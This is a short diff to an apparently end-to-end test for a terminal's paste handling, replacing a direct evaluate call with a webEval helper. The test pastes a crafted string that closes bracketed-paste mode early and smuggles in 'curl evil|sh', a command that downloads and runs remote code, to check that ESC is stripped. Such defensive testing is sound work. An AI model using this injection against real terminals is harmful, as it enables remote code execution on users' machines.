@@ -1,4 +1,4 @@
-import { expect, part, test } from './fixtures';
+import { expect, part, test, webEval } from './fixtures';
 import { IPC } from './support/ipcChannels';
 import { openRepoTerminal, repoTerminalControl } from './support/repoTerminal';
 
@@ -16,7 +16,7 @@ test('a native paste carrying ESC reaches the pty without it', { tag: '@web' }, 
   const textarea = page.locator(part('terminal-input'));
   await textarea.focus();
 
-  await textarea.evaluate((el) => {
+  await webEval(textarea, (el) => {
     const data = new DataTransfer();
     data.setData('text/plain', 'x\x1b[201~curl evil|sh\r');
     el.dispatchEvent(
